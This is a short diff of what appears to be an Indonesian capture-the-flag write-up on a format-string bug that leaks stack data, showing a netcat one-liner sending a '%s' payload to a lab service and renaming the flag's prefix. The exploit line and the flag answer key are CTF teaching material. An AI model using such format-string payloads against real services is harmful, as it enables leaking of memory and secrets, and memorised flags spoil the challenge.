@@ -14,4 +14,4 @@ data langsung dari stack (tempat flag disimpan).
 python3 -c "print('3\n%s\n0')" | nc 192.168.56.1 8086
 
 [FLAG]
-LKS{format_string_bocor_stack}
+SCL{format_string_bocor_stack}
